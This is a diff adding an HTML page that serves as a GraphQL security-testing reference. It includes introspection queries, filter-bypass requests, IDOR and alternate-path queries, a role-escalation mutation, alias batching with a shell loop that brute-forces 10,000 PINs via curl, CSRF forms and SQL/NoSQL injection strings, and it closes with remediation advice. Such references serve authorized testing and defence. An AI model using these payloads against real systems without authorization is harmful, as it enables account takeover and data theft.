@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>GraphQL — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Graph<span>QL</span></div>
+  <span class="tag">GraphQL reference · schemas, objects, mutations and batching</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>GraphQL — Reference</h1>
+    <div class="sub">The client writes the question. The server has to decide, field by field, whether to answer</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing <strong>GraphQL APIs</strong>. The examples were checked against graphql-php 15, which follows the reference implementation (graphql-js) closely; other engines word their errors differently and behave the same. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find the endpoint and how it takes a request (POST JSON, GET, a list, a form).</span><span class="ln">2. Get the schema: introspection, a way around its filter, or the errors.</span><span class="ln">3. Read it for what the client never uses: fields, arguments, mutations, input fields.</span><span class="ln">4. For every type that matters, list every path that leads to it. Try them all.</span><span class="ln">5. For every argument that names an object, try somebody else's object.</span><span class="ln">6. Mutations: fields of the input object nobody mentioned, ids that are not yours, no old password.</span><span class="ln">7. Limits: count what the server counts (requests) and what you can send (aliases, lists).</span></code></pre>
+<h1 id="finding-it-and-talking-to-it">Finding it and talking to it</h1>
+<pre><code><span class="ln">/graphql   /api/graphql   /graphql/v1   /v1/graphql   /query   /gql   /graphiql   /playground</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># is it GraphQL? every engine answers this</span></span><span class="ln">{"query": "{ __typename }"}                      -&gt; {"data": {"__typename": "Query"}}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the same request in its other forms</span></span><span class="ln">POST  Content-Type: application/json             {"query": "...", "variables": {...}, "operationName": "..."}</span><span class="ln">POST  a list                                     [{"query": "..."}, {"query": "..."}]</span><span class="ln">GET   /graphql?query=...&amp;variables=...</span><span class="ln">POST  application/x-www-form-urlencoded          query=...</span></code></pre>
+<p>The queries a site sends are in its JavaScript, next to the path. Read them before anything else: they show the names, the arguments and how the ids look.</p>
+<h1 id="introspection">Introspection</h1>
+<pre><code><span class="ln"><span class="c-cmt"># the root types</span></span><span class="ln">{ __schema { queryType { name } mutationType { name } } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># everything that can be asked at the top, with arguments</span></span><span class="ln">{ __schema { queryType { fields { name description args { name type { name kind ofType { name } } } } } } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># every type and its fields</span></span><span class="ln">{ __schema { types { name kind fields { name } } } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># one type</span></span><span class="ln">{ __type(name: "User") { fields { name type { name kind ofType { name } } } } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># what an input object accepts, and the values of an enum</span></span><span class="ln">{ __type(name: "RegisterInput") { inputFields { name type { name kind } } } }</span><span class="ln">{ __type(name: "Role") { enumValues { name } } }</span></code></pre>
+<p>Compare the schema with what the client uses. What is in one and not in the other is where to look: queries no page calls, fields no page shows, mutations with <code>dev</code>, <code>debug</code>, <code>internal</code> or <code>admin</code> in the name, descriptions written for colleagues.</p>
+<h1 id="fields">Fields nobody asked for</h1>
+<p>The page asks for <code>name</code>. The type may have <code>email</code>, <code>password</code>, <code>token</code>, <code>notes</code>.</p>
+<pre><code><span class="ln">{ users { id username email password role } }</span><span class="ln">{ posts { title author { username email role } } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># several things in one request, each under a name of its own</span></span><span class="ln">{ a: users { username } b: me { role } c: posts { title } }</span></code></pre>
+<h1 id="objects">Somebody else's object</h1>
+<pre><code><span class="ln"><span class="c-cmt"># numbers: look for the gap in what the site lists</span></span><span class="ln">{ post(id: 3) { title body private } }</span><span class="ln">{ a1: post(id: 1) { title } a2: post(id: 2) { title } a3: post(id: 3) { title } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># global ids are the type and the number in base64: VXNlcjox is User:1</span></span><span class="ln">echo VXNlcjox | base64 --decode</span><span class="ln">printf 'User:2' | base64</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># node takes any type, and a fragment picks the fields for each</span></span><span class="ln">{ node(id: "VXNlcjoy") { __typename ... on User { username email role } } }</span></code></pre>
+<p>Check twice: signed in as somebody else, and not signed in at all.</p>
+<h1 id="paths">The same object through another door</h1>
+<p>Access is checked where somebody remembered to check it: on a field. A type has as many doors as there are fields that return it.</p>
+<pre><code><span class="ln">{ user(id: "2") { email } }                                  Not authorized</span><span class="ln">{ node(id: "VXNlcjoy") { ... on User { email } } }           by its global id</span><span class="ln">{ posts { author { email } } }                               from a public list</span><span class="ln">{ me { friends { email } } }                                 from an object of mine</span><span class="ln">{ search(q: "") { ... on User { email } } }                  from the search</span><span class="ln">mutation { updateUser(id: "2", input: {}) { email } }        from what a mutation returns</span><span class="ln">{ station { transmitter { key } } }                          the guarded object, nested in an open one</span></code></pre>
+<p>List every field in the schema whose type is the one you want, and try each.</p>
+<h1 id="closed">When the schema is closed</h1>
+<p>A filter in front of the engine reads the request as text, and text can be written in more than one way.</p>
+<table>
+<thead><tr><th>Request</th><th>Gets past a filter that</th></tr></thead>
+<tbody>
+<tr><td><code>{ __type(name: "Query") { fields { name } } }</code></td><td>blocks <code>__schema</code> and forgets <code>__type</code></td></tr>
+<tr><td><code>{ __schema</code> + newline or comma + <code>{ ... } }</code></td><td>looks for <code>__schema{</code></td></tr>
+<tr><td><code>{"query": "{ \u005f\u005fschema { ... } }"}</code></td><td>reads the body without decoding the JSON</td></tr>
+<tr><td><code>{ ... on Query { __schema { ... } } }</code></td><td>only looks at the top-level fields</td></tr>
+<tr><td>the same query by GET, as a form or inside a list</td><td>only looks at one kind of request</td></tr>
+<tr><td><code>query a { __typename } query b { __schema { ... } }</code> with <code>"operationName": "b"</code></td><td>only looks at the first operation</td></tr>
+</tbody>
+</table>
+<p><code>__typename</code> is nearly never blocked, and it tells you the name of the type you are standing on.</p>
+<h1 id="suggestions">When introspection is really off</h1>
+<p>The engine still validates every request against the schema, and its errors still help.</p>
+<pre><code><span class="ln">{ usr }                    Cannot query field "usr" on type "Query". Did you mean "user" or "users"?</span><span class="ln">{ user }                   Field "user" argument "id" of type "ID!" is required but not provided.</span><span class="ln">{ users }                  Field "users" of type "[User!]!" must have a sub selection.</span><span class="ln">{ users { pasword } }      Cannot query field "pasword" on type "User". Did you mean "password"?</span><span class="ln">mutation { regster }       Cannot query field "regster" on type "Mutation". Did you mean "register"?</span></code></pre>
+<p>A wrong name is corrected when it is close enough to a real one (roughly four letters in ten may differ). A right name without arguments is answered with its arguments and their types. A request that fails validation is <strong>not run</strong>: probing mutations this way changes nothing.</p>
+<pre><code><span class="ln"><span class="c-cmt"># words most APIs have, each a letter short, so that the right ones come back corrected</span></span><span class="ln">for w in user users staff admin account me config settings secret secrets debug flag token login register; do ...</span></code></pre>
+<p>Feed it the words of the site itself (its pages, its JavaScript) before any generic list.</p>
+<h1 id="mutations">Mutations</h1>
+<pre><code><span class="ln"><span class="c-cmt"># fields of the input object that the form does not send</span></span><span class="ln">mutation { register(input: {username: "zq", password: "...", role: ADMIN}) { id role } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># somebody else's object, by id</span></span><span class="ln">mutation { updateUser(id: "1", input: {email: "me@example.test"}) { id email } }</span><span class="ln">mutation { updateUser(id: "1", input: {password: "..."}) { id } }</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># no old password asked: whoever sends it from the victim's browser owns the account</span></span><span class="ln">mutation { changePassword(newPassword: "...") }</span></code></pre>
+<p>An enum value is written without quotes. The role worth having is one somebody already has: look for it in what the API returns (<code>{ users { role } }</code>).</p>
+<h1 id="batching">Many in one request</h1>
+<p>A limit on attempts usually counts HTTP requests. GraphQL lets one request carry many operations.</p>
+<pre><code><span class="ln"><span class="c-cmt"># aliases: the same field, each time under another name</span></span><span class="ln">mutation {</span><span class="ln">  a0000: login(username: "admin", password: "123456") { token }</span><span class="ln">  a0001: login(username: "admin", password: "admin") { token }</span><span class="ln">  ...</span><span class="ln">}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a list of requests, where the server accepts one</span></span><span class="ln">[{"query": "mutation { verify(code: \"0000\") }"}, {"query": "mutation { verify(code: \"0001\") }"}]</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># from a shell: ten thousand PINs</span></span><span class="ln">Q="mutation { $(for n in $(seq -w 0 9999); do printf 'a%s: verify(code: "%s") { ok } ' "$n" "$n"; done) }"</span><span class="ln">printf '%s' "$Q" | python3 -c 'import json, sys; print(json.dumps({"query": sys.stdin.read()}))' | curl -s URL -H 'Content-Type: application/json' -d @-</span></code></pre>
+<p>The answer has one entry per alias: look for the one that is not like the others. The same trick multiplies the cost of an expensive field, so measure before sending ten thousand of anything to a server that is not yours.</p>
+<h1 id="csrf">CSRF</h1>
+<p>A JSON POST cannot be sent from another site without the browser asking first (a preflight). The other forms of a GraphQL request can.</p>
+<pre><code><span class="ln"><span class="c-cmt"># a mutation in the address: a link, a redirect or location = ... is enough</span></span><span class="ln">/graphql?query=mutation{changePassword(newPassword:"...")}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a form, where the server reads application/x-www-form-urlencoded or text/plain</span></span><span class="ln">&lt;form method="post" action="https://target/graphql"&gt;&lt;input name="query" value="mutation { ... }"&gt;&lt;/form&gt;</span></code></pre>
+<table>
+<thead><tr><th>The session cookie is</th><th>A link (GET) carries it</th><th>A cross-site form (POST) carries it</th></tr></thead>
+<tbody>
+<tr><td><code>SameSite=Lax</code>, or has no SameSite at all</td><td>yes</td><td>no</td></tr>
+<tr><td><code>SameSite=None</code></td><td>yes</td><td>yes</td></tr>
+<tr><td><code>SameSite=Strict</code></td><td>no</td><td>no</td></tr>
+</tbody>
+</table>
+<p>Test it without a victim first: send the mutation by GET with no session. An answer such as "sign in first" means it was run.</p>
+<h1 id="injection-through-an-argument">Injection through an argument</h1>
+<p>An argument ends up somewhere: a SQL query, a MongoDB filter, a file name, a command. GraphQL only delivers it.</p>
+<pre><code><span class="ln">{ search(q: "x' OR '1'='1") { title } }</span><span class="ln">{ user(filter: "{\"username\": {\"$ne\": null}}") { username } }</span><span class="ln">query($f: JSON) { users(filter: $f) { username } }        with variables {"f": {"role": {"$ne": "x"}}}</span></code></pre>
+<p>Variables keep the quoting out of the way, and the usual tools work once the request is saved to a file with a marker in the argument.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<p>Report the data that was read or changed and the request that did it, with the account it was sent from.</p>
+<ul>
+<li><strong>Authorize in the resolver of the object</strong>, not in the field that happens to return it: every path to a type then gets the same answer.</li>
+<li>Check ownership on every argument that names an object, in queries and in mutations.</li>
+<li>Input objects: list the fields a client may set. A role is never one of them.</li>
+<li>Changing a password or an email asks for the current password.</li>
+<li>Count operations, not requests: limit aliases and the length of lists, and limit by account.</li>
+<li>Mutations only by POST with <code>application/json</code>. Queries by GET only if nothing depends on a cookie.</li>
+<li>Turn introspection off in production if the API is not public, and turn the suggestions off with it. Neither is access control.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
